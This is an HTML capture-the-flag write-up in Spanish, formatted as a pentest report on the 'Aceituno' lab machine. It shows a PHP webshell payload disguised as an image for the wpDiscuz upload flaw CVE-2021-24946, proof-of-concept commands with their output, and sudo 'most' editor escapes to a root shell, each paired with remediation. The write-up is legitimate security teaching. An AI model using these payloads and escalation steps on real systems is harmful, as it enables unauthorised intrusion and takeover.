@@ -1,0 +1,323 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<style>html,body{margin:0}img{max-width:100%}[hidden]{display:none!important}</style>
+<title>Aceituno · Informe Pentest</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap">
+<style>
+  :root{
+    --bg:#f4f1f0; --surface:#ffffff; --surface-2:#ece6e5; --border:#dcd3d2;
+    --fg:#17110f; --fg-muted:#6c5f5c; --accent:#c42030; --accent-soft:#f6dadd;
+    --crit:#c62a2f; --high:#d9620a; --med:#b8860b; --low:#2f7d4a; --info:#5b6673;
+    --mono:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
+    --sans:"Inter",system-ui,-apple-system,sans-serif;
+    --display:"Space Grotesk",var(--sans);
+  }
+  @media (prefers-color-scheme:dark){:root:not([data-theme="light"]){
+    --bg:#0b0d10; --surface:#14161c; --surface-2:#1b1e26; --border:#2b2b35;
+    --fg:#e8e9ec; --fg-muted:#969aa4; --accent:#ff4d4d; --accent-soft:#2a1317;
+    --crit:#ff6b6e; --high:#ff9a4d; --med:#e8c35a; --low:#5fd38a; --info:#9aa7b4;
+    color-scheme:dark;
+  }}
+  :root[data-theme="dark"]{
+    --bg:#0b0d10; --surface:#14161c; --surface-2:#1b1e26; --border:#2b2b35;
+    --fg:#e8e9ec; --fg-muted:#969aa4; --accent:#ff4d4d; --accent-soft:#2a1317;
+    --crit:#ff6b6e; --high:#ff9a4d; --med:#e8c35a; --low:#5fd38a; --info:#9aa7b4;
+    color-scheme:dark;
+  }
+  *{box-sizing:border-box}
+  body{background:var(--bg);color:var(--fg);font-family:var(--sans);line-height:1.6;font-size:15px}
+  .wrap{max-width:960px;margin-inline:auto;padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px))}
+  h1,h2,h3{font-family:var(--display);line-height:1.2;text-wrap:balance;margin:0}
+  h2{font-size:1.5rem;font-weight:600;margin-bottom:.35rem}
+  h3{font-size:1.1rem;font-weight:600}
+  p{margin:.5rem 0}
+  a{color:var(--accent)}
+  code,kbd{font-family:var(--mono);font-size:.86em}
+  pre{background:var(--surface-2);border:1px solid var(--border);border-radius:8px;padding:.8rem 1rem;overflow-x:auto;font-family:var(--mono);font-size:.84rem;line-height:1.45}
+  section{padding-block:2.4rem;border-bottom:1px solid var(--border)}
+  .eyebrow{font-family:var(--mono);font-size:.72rem;letter-spacing:.14em;text-transform:uppercase;color:var(--accent);margin-bottom:.9rem}
+  .hero{background:linear-gradient(135deg,#0b0d10 0%,#2a0e13 100%);color:#e6edf3;
+    margin-top:calc(-1 * env(safe-area-inset-top,0px));
+    padding-top:calc(env(safe-area-inset-top,0px) + 2.6rem);padding-bottom:2.6rem;border-bottom:1px solid var(--border)}
+  .hero .eyebrow{color:#ff5c5c}
+  .hero h1{font-size:clamp(2rem,6vw,3rem);font-weight:700;color:#fff;margin-bottom:.4rem}
+  .hero .sub{color:#9aa7b4;font-size:1.05rem;max-width:60ch}
+  .hero .meta{display:flex;flex-wrap:wrap;gap:.5rem 1.6rem;margin-top:1.4rem;font-family:var(--mono);font-size:.8rem;color:#9aa7b4}
+  .hero .meta b{color:#e6edf3;font-weight:500}
+  .pwn{display:inline-flex;align-items:center;gap:.5rem;margin-top:1.5rem;padding:.5rem .95rem;border:1px solid #ff6b6e;border-radius:999px;color:#ff8a8c;font-family:var(--mono);font-size:.8rem;letter-spacing:.08em}
+  .pwn::before{content:"";width:8px;height:8px;border-radius:50%;background:#ff6b6e;box-shadow:0 0 10px #ff6b6e}
+  .chip{display:inline-flex;align-items:center;font-family:var(--mono);font-size:.68rem;font-weight:500;letter-spacing:.06em;text-transform:uppercase;padding:.2rem .5rem;border-radius:5px;border:1px solid;white-space:nowrap}
+  .sev-crit{color:var(--crit);border-color:var(--crit);background:color-mix(in srgb,var(--crit) 12%,transparent)}
+  .sev-high{color:var(--high);border-color:var(--high);background:color-mix(in srgb,var(--high) 12%,transparent)}
+  .sev-med{color:var(--med);border-color:var(--med);background:color-mix(in srgb,var(--med) 12%,transparent)}
+  .sev-low{color:var(--low);border-color:var(--low);background:color-mix(in srgb,var(--low) 12%,transparent)}
+  .tiles{display:grid;grid-template-columns:repeat(auto-fit,minmax(130px,1fr));gap:.8rem;margin-top:1.3rem}
+  .tile{background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:1rem}
+  .tile .n{font-family:var(--display);font-size:1.9rem;font-weight:700;font-variant-numeric:tabular-nums;line-height:1}
+  .tile .l{font-size:.78rem;color:var(--fg-muted);margin-top:.35rem}
+  .tbl-scroll{overflow-x:auto;margin-top:1.2rem;border:1px solid var(--border);border-radius:10px}
+  table{border-collapse:collapse;width:100%;min-width:560px;font-size:.88rem}
+  th,td{text-align:left;padding:.65rem .8rem;border-bottom:1px solid var(--border);vertical-align:top}
+  th{font-family:var(--mono);font-size:.7rem;letter-spacing:.08em;text-transform:uppercase;color:var(--fg-muted);background:var(--surface-2)}
+  tr:last-child td{border-bottom:none}
+  td .cvss{font-family:var(--mono);font-size:.74rem;color:var(--fg-muted)}
+  .grid2{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:.8rem;margin-top:1.2rem}
+  .info-card{background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:1rem 1.1rem}
+  .info-card h3{font-size:.82rem;font-family:var(--mono);text-transform:uppercase;letter-spacing:.08em;color:var(--accent);margin-bottom:.6rem}
+  .kv{display:flex;justify-content:space-between;gap:1rem;padding:.25rem 0;border-bottom:1px dashed var(--border);font-size:.86rem}
+  .kv:last-child{border-bottom:none}
+  .kv b{font-family:var(--mono);font-weight:500;color:var(--fg)}
+  .kv span{color:var(--fg-muted);text-align:right}
+  .chain{display:grid;gap:.85rem;margin-top:1.2rem;counter-reset:step}
+  .step{position:relative;background:var(--surface);border:1px solid var(--border);border-left:3px solid var(--accent);border-radius:8px;padding:.9rem 1.1rem .9rem 3rem;counter-increment:step}
+  .step::before{content:counter(step);position:absolute;left:1rem;top:50%;transform:translateY(-50%);width:1.5rem;height:1.5rem;border-radius:50%;background:var(--accent);color:#fff;font-family:var(--mono);font-size:.78rem;font-weight:700;display:flex;align-items:center;justify-content:center}
+  .step h3{font-size:.95rem;margin-bottom:.15rem}
+  .step p{margin:0;color:var(--fg-muted);font-size:.86rem}
+  .finding{background:var(--surface);border:1px solid var(--border);border-radius:12px;padding:1.2rem 1.4rem;margin-top:1rem}
+  .finding header{display:flex;flex-wrap:wrap;gap:.7rem;align-items:center;margin-bottom:.4rem}
+  .finding h3{font-size:1.12rem}
+  .finding .cvss-line{font-family:var(--mono);font-size:.76rem;color:var(--fg-muted);margin-bottom:.9rem}
+  .finding .block-label{font-family:var(--mono);font-size:.72rem;letter-spacing:.08em;text-transform:uppercase;color:var(--accent);margin-top:1.1rem;margin-bottom:.35rem}
+  .lesson{background:var(--surface-2);border-left:3px solid var(--high);border-radius:6px;padding:.75rem 1rem;margin-top:1rem;font-size:.9rem;color:var(--fg-muted)}
+  .lesson b{color:var(--high)}
+  footer{border-top:1px solid var(--border);padding-block:1.6rem;color:var(--fg-muted);font-size:.8rem}
+  .backlink{display:inline-block;color:#9aa7b4;text-decoration:none;font-family:var(--mono);font-size:.78rem;margin-top:1rem}
+  .backlink:hover{color:#ff5c5c}
+</style>
+</head>
+<body>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">The Hacker Labs · Informe de pentest</div>
+    <h1>Aceituno</h1>
+    <p class="sub">WordPress con plugin de comentarios vulnerable (CVE-2021-24946). Loot de BD con tabla oculta. Escalada a root por <code>sudo most</code> con GTFOBins.</p>
+    <div class="meta">
+      <span><b>Plataforma</b> The Hacker Labs</span>
+      <span><b>SO</b> Debian 12 (bookworm)</span>
+      <span><b>Dificultad</b> Media</span>
+      <span><b>Fecha</b> 2026-11-30</span>
+    </div>
+    <div class="pwn">ROOT COMPROMISE — AMBAS FLAGS CAPTURADAS</div>
+  </div>
+</header>
+
+<section id="resumen">
+  <div class="wrap">
+    <div class="eyebrow">0 · Resumen ejecutivo</div>
+    <h2>Dos descuidos encadenados</h2>
+    <p>Un plugin de comentarios de WordPress (wpDiscuz 7.0.4) acepta subidas de ficheros con solo validar el <i>Content-Type</i> declarado y los <i>magic bytes</i> del contenido — sin comprobar la extensión real. Un atacante remoto, sin autenticarse, sube un <code>.php</code> disfrazado de PNG y consigue RCE como <code>www-data</code>. En el sistema, la escalada a root se consigue porque <code>aceituno</code> puede ejecutar <code>/usr/bin/most</code> como root sin contraseña, y <code>most</code> (como todo pager) permite abrir o editar cualquier fichero del sistema — en este caso <code>/root/root.txt</code> directamente, o lanzar un shell root a través de su editor por defecto.</p>
+    <div class="tiles">
+      <div class="tile"><div class="n">6</div><div class="l">Hallazgos</div></div>
+      <div class="tile"><div class="n">1</div><div class="l">Críticos (CVSS ≥ 9)</div></div>
+      <div class="tile"><div class="n">2</div><div class="l">Altos</div></div>
+      <div class="tile"><div class="n">3</div><div class="l">Medios + info</div></div>
+    </div>
+  </div>
+</section>
+
+<section id="contexto">
+  <div class="wrap">
+    <div class="eyebrow">1 · Contexto y superficie</div>
+    <h2>Perímetro del objetivo</h2>
+    <div class="grid2">
+      <div class="info-card">
+        <h3>Host</h3>
+        <div class="kv"><b>IP (laboratorio)</b><span>192.168.X.X</span></div>
+        <div class="kv"><b>Vhost</b><span>aceituno.thl</span></div>
+        <div class="kv"><b>SO</b><span>Debian 12</span></div>
+        <div class="kv"><b>Arquitectura</b><span>x86_64</span></div>
+      </div>
+      <div class="info-card">
+        <h3>Servicios</h3>
+        <div class="kv"><b>22 / ssh</b><span>OpenSSH 9.2p1</span></div>
+        <div class="kv"><b>80 / http</b><span>Apache 2.4.59 + WP 6.5.2</span></div>
+        <div class="kv"><b>443 / https</b><span>Apache default (señuelo)</span></div>
+        <div class="kv"><b>3306 / mysql</b><span>MariaDB 10.11.6</span></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="hallazgos">
+  <div class="wrap">
+    <div class="eyebrow">2 · Resumen de hallazgos</div>
+    <h2>Tabla de vulnerabilidades</h2>
+    <div class="tbl-scroll"><table>
+      <thead><tr><th>#</th><th>Hallazgo</th><th>Severidad</th><th>CVSS 3.1</th></tr></thead>
+      <tbody>
+        <tr><td>F-01</td><td>wpDiscuz 7.0.4 — Unauth upload bypass (CVE-2021-24946)</td><td><span class="chip sev-crit">Crítica</span></td><td><span class="cvss">AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H &nbsp;=&nbsp; <b>9.8</b></span></td></tr>
+        <tr><td>F-02</td><td><code>sudo NOPASSWD: /usr/bin/most</code> — escalada a root (GTFOBins)</td><td><span class="chip sev-high">Alta</span></td><td><span class="cvss">AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H &nbsp;=&nbsp; <b>7.8</b></span></td></tr>
+        <tr><td>F-03</td><td>Ejecución PHP habilitada en <code>wp-content/uploads</code></td><td><span class="chip sev-high">Alta</span></td><td><span class="cvss">AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H &nbsp;=&nbsp; <b>9.8</b> (chained)</span></td></tr>
+        <tr><td>F-04</td><td>Credenciales del sistema almacenadas en tabla custom de la BD</td><td><span class="chip sev-med">Media</span></td><td><span class="cvss">AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N &nbsp;=&nbsp; <b>6.2</b></span></td></tr>
+        <tr><td>F-05</td><td>MariaDB bindeada a 0.0.0.0 (TCP 3306 expuesto)</td><td><span class="chip sev-low">Baja</span></td><td><span class="cvss">AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N &nbsp;=&nbsp; <b>5.3</b></span></td></tr>
+        <tr><td>F-06</td><td>Divulgación de versión por <code>readme.txt</code> accesible</td><td><span class="chip sev-low">Info</span></td><td><span class="cvss">AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N &nbsp;=&nbsp; <b>5.3</b></span></td></tr>
+      </tbody>
+    </table></div>
+  </div>
+</section>
+
+<section id="cadena">
+  <div class="wrap">
+    <div class="eyebrow">3 · Cadena de ataque</div>
+    <h2>Seis pasos hasta root</h2>
+    <div class="chain">
+      <div class="step"><h3>Reconocimiento</h3><p>Nmap descubre cuatro puertos: SSH, HTTP (WordPress 6.5.2), HTTPS (señuelo), MariaDB. El HTML de la portada redirige a un vhost — se añade a <code>/etc/hosts</code>.</p></div>
+      <div class="step"><h3>Fingerprint de plugin</h3><p>El <code>readme.txt</code> del plugin <b>wpDiscuz</b> declara versión <b>7.0.4</b>, vulnerable a CVE-2021-24946 (upload arbitrario no autenticado).</p></div>
+      <div class="step"><h3>RCE sin autenticación</h3><p>El exploit público (Exploit-DB 49967) extrae el nonce <code>wmuSecurity</code> y el <code>wc_post_id</code> del post, y envía un multipart a <code>admin-ajax.php</code> con un <code>.php</code> declarando <i>Content-Type: image/png</i> y magic bytes GIF. Webshell escrita en <code>wp-content/uploads</code>.</p></div>
+      <div class="step"><h3>Loot y pivot por BD</h3><p><code>wp-config.php</code> entrega las credenciales de la BD. La password NO abre la cuenta del sistema. Enumerando tablas, aparece una tabla custom no-WordPress que sí guarda una credencial útil.</p></div>
+      <div class="step"><h3>User access</h3><p>SSH como <code>aceituno</code>. Flag de usuario conseguida. <code>sudo -l</code> revela el premio: <code>NOPASSWD: /usr/bin/most</code>.</p></div>
+      <div class="step"><h3>Privesc a root</h3><p><code>sudo most &lt;cualquier-fichero&gt;</code>. Dentro, la tecla <b>E</b> lanza el editor por defecto (<code>vim</code>) como root → <code>:!bash</code> → shell root. Alternativa: <b>Ctrl-X Ctrl-F</b> lee directamente <code>/root/root.txt</code> sin siquiera necesitar shell.</p></div>
+    </div>
+  </div>
+</section>
+
+<section id="detalle">
+  <div class="wrap">
+    <div class="eyebrow">4 · Detalle por hallazgo</div>
+    <h2>Evidencia y remediación</h2>
+
+    <article class="finding">
+      <header><h3>F-01 · wpDiscuz 7.0.4 — Upload bypass no autenticado (CVE-2021-24946)</h3><span class="chip sev-crit">Crítica</span></header>
+      <div class="cvss-line">CVSS 3.1 · AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H = 9.8 · CWE-434</div>
+      <p>El endpoint <code>admin-ajax.php?action=wmuUploadFiles</code> acepta subidas en los comentarios. El filtro valida (a) el <code>Content-Type</code> declarado por el cliente y (b) los primeros bytes del fichero contra una lista de magic numbers de imágenes. <b>No valida la extensión final del fichero escrito</b>. Un adjunto con nombre <code>x.php</code>, Content-Type <code>image/png</code> y cuerpo que empieza por <code>GIF89a;</code> seguido de <code>&lt;?php&nbsp;system($_GET['cmd']);&nbsp;?&gt;</code> queda almacenado como <code>.php</code> ejecutable en <code>wp-content/uploads/YYYY/MM/</code>.</p>
+      <div class="block-label">Prueba de concepto</div>
+<pre>python3 49967.py -u http://aceituno.thl -p /2024/04/23/hola-mundo/
+# [+] Upload Success... Webshell path: http://aceituno.thl/wp-content/uploads/.../&lt;random&gt;.php
+
+curl -s "$SHELL?cmd=id"
+# uid=33(www-data) gid=33(www-data) groups=33(www-data)</pre>
+      <div class="block-label">Remediación</div>
+      <ul>
+        <li>Actualizar el plugin a <code>&ge; 7.0.5</code>.</li>
+        <li>Validar MIME con <code>finfo_file()</code> sobre el contenido real, nunca con el <code>$_FILES['x']['type']</code> declarado por el cliente.</li>
+        <li>Lista blanca de extensiones permitidas, no lista negra.</li>
+        <li>Renombrar los adjuntos a hashes y servirlos por un handler que fuerce <code>Content-Disposition: attachment</code>.</li>
+      </ul>
+    </article>
+
+    <article class="finding">
+      <header><h3>F-02 · <code>sudo NOPASSWD</code> sobre <code>/usr/bin/most</code></h3><span class="chip sev-high">Alta</span></header>
+      <div class="cvss-line">CVSS 3.1 · AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H = 7.8 · CWE-250</div>
+      <p><code>most</code> es un paginador. Todo pager / editor que pueda ejecutarse como root a través de sudo es una cuenta de root escondida — es exactamente el supuesto que recoge <a href="https://gtfobins.github.io/gtfobins/most/">GTFOBins</a>. En esta versión concreta no existe la tecla clásica <code>!</code> (shell), pero la ayuda interna ofrece dos escapes equivalentes:</p>
+      <div class="block-label">Vía A — lectura arbitraria (flag sin shell)</div>
+<pre>sudo most /etc/profile
+Ctrl-X Ctrl-F         → "Find file:"
+Ctrl-U                → borrar ruta preseleccionada
+/root/root.txt        → Enter
+# El fichero aparece en pantalla (most lo leyó como root)</pre>
+      <div class="block-label">Vía B — shell root completa</div>
+<pre>sudo most /etc/profile
+E                     → lanza $EDITOR (en Debian 12: /usr/bin/editor → vim)
+:!bash                → spawn de bash heredando euid=0
+# id
+uid=0(root) gid=0(root)</pre>
+      <p>Intentar pasar <code>EDITOR=/bin/bash</code> al <code>sudo</code> falla porque la directiva <code>env_reset</code> está activa y <code>EDITOR</code> no está en <code>env_keep</code>. No hace falta — el editor por defecto del sistema basta.</p>
+      <div class="block-label">Remediación</div>
+      <ul>
+        <li>Retirar la línea del <code>sudoers</code>.</li>
+        <li>Si realmente se necesita que <code>aceituno</code> lea un fichero concreto como root, usar <code>Cmnd_Alias</code> apuntando a un wrapper específico (p. ej. <code>sudo cat /var/log/foo.log</code>), nunca un pager/editor.</li>
+        <li>Revisar periódicamente los sudoers con <code>sudo -l</code> por cuenta y con herramientas tipo <code>sudo_killer</code>.</li>
+      </ul>
+    </article>
+
+    <article class="finding">
+      <header><h3>F-03 · PHP ejecutable en <code>wp-content/uploads</code></h3><span class="chip sev-high">Alta</span></header>
+      <div class="cvss-line">CVSS 3.1 · encadenado con F-01 eleva a RCE</div>
+      <p>Aunque F-01 permitiera escribir el <code>.php</code> en el filesystem, el impacto solo se materializa porque Apache procesa <code>.php</code> dentro del directorio de uploads. Esta es una defensa en profundidad ausente.</p>
+      <div class="block-label">Remediación</div>
+<pre># /var/www/html/wordpress/wp-content/uploads/.htaccess
+&lt;FilesMatch "\.(php|phtml|phar|pl|py)$"&gt;
+    Require all denied
+&lt;/FilesMatch&gt;</pre>
+      <p>Alternativa limpia a nivel <code>&lt;Directory&gt;</code> en la config de Apache. Verificar con un POC inocuo (p. ej. un <code>phpinfo.php</code> subido manualmente) que ya no se ejecuta.</p>
+    </article>
+
+    <article class="finding">
+      <header><h3>F-04 · Credenciales del sistema en tabla custom de la BD</h3><span class="chip sev-med">Media</span></header>
+      <div class="cvss-line">CVSS 3.1 · AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N = 6.2 · CWE-312</div>
+      <p>Una tabla no-WordPress dentro de la propia base de datos de la aplicación guarda, en claro, un par <code>usuario/contraseña</code> que abre una cuenta del sistema. Cualquier compromiso parcial que permita leer la BD (SQLi, RCE en PHP, lectura de <code>wp-config.php</code>) entrega esa credencial.</p>
+      <div class="block-label">Remediación</div>
+      <ul>
+        <li>No usar la BD de la aplicación como almacén de secretos del sistema operativo.</li>
+        <li>Si existen credenciales que la aplicación necesita, cifrarlas en reposo con una clave que no viva en el mismo servidor.</li>
+        <li>Limitar el usuario de MySQL de la aplicación a sus tablas (GRANTS específicos, no <code>ALL</code> sobre la BD entera).</li>
+        <li>Rotar la credencial expuesta tras detección.</li>
+      </ul>
+    </article>
+
+    <article class="finding">
+      <header><h3>F-05 · MariaDB expuesta en 0.0.0.0</h3><span class="chip sev-low">Baja</span></header>
+      <div class="cvss-line">CVSS 3.1 · AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N = 5.3</div>
+      <p>El demonio escucha en todas las interfaces aunque la aplicación conecta por <code>localhost</code>. Reduce la superficie de ataque y elimina un canal potencial de brute-force / enumeración.</p>
+      <div class="block-label">Remediación</div>
+<pre># /etc/mysql/mariadb.conf.d/50-server.cnf
+[mysqld]
+bind-address = 127.0.0.1</pre>
+    </article>
+
+    <article class="finding">
+      <header><h3>F-06 · Divulgación de versión de plugin por <code>readme.txt</code></h3><span class="chip sev-low">Info</span></header>
+      <div class="cvss-line">CVSS 3.1 · AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N = 5.3 · CWE-200</div>
+      <p>Los <code>readme.txt</code> y <code>changelog.txt</code> de los plugins de WordPress son accesibles por defecto y revelan la versión exacta. Acelera la elección del exploit al atacante sin aportar valor al visitante.</p>
+      <div class="block-label">Remediación</div>
+<pre># Apache: bloquear patrón global de metadatos
+&lt;FilesMatch "^(readme|changelog|license)\.(txt|md|html)$"&gt;
+    Require all denied
+&lt;/FilesMatch&gt;</pre>
+    </article>
+
+    <div class="lesson"><b>Patrón común:</b> cuatro de los seis hallazgos son <i>hardening ausente</i> en vez de bugs explotables en sí mismos. En una pentest real, documentar F-03, F-05 y F-06 es tanto o más útil que F-01: eliminan rutas enteras de explotación futura.</div>
+  </div>
+</section>
+
+<section id="loot">
+  <div class="wrap">
+    <div class="eyebrow">5 · Apéndice · Loot</div>
+    <h2>Material recuperado</h2>
+    <p>Los valores sensibles (flags, contraseñas, hashes) se mantienen fuera de este informe público para no estropear el reto. Quedan archivados en el dossier local junto a la captura original.</p>
+    <div class="grid2">
+      <div class="info-card">
+        <h3>Flags</h3>
+        <div class="kv"><b>user.txt</b><span>recuperada ✓ (omitida)</span></div>
+        <div class="kv"><b>root.txt</b><span>recuperada ✓ (omitida)</span></div>
+      </div>
+      <div class="info-card">
+        <h3>Credenciales</h3>
+        <div class="kv"><b>WP DB</b><span>wp_user : omitida</span></div>
+        <div class="kv"><b>Sistema</b><span>aceituno : omitida</span></div>
+      </div>
+      <div class="info-card">
+        <h3>Hashes</h3>
+        <div class="kv"><b>root (shadow)</b><span>yescrypt, no cracked</span></div>
+        <div class="kv"><b>Aceituno (WP)</b><span>phpass, no cracked</span></div>
+      </div>
+      <div class="info-card">
+        <h3>Observaciones</h3>
+        <div class="kv"><b><code>.bash_history</code> de root</b><span>→ <code>/dev/null</code> (anti-forense)</span></div>
+        <div class="kv"><b><code>.mysql_history</code> de root</b><span>→ <code>/dev/null</code></span></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section id="certificado">
+  <div class="wrap">
+    <div class="eyebrow">Certificado</div>
+    <h2>Máquina completada</h2>
+    <p>El certificado emitido por The Hacker Labs se añadirá aquí cuando se publique la imagen en <code>certificado.png</code>.</p>
+  </div>
+</section>
+
+<footer>
+  <div class="wrap">
+    Portfolio de <strong>leinadfh</strong> · The Hacker Labs · Aceituno — Informe de pentest con fines educativos · Laboratorio propio autorizado · 30 nov 2026
+    <br><a class="backlink" href="../">← volver al índice</a>
+  </div>
+</footer>
+
+</body>
+</html>
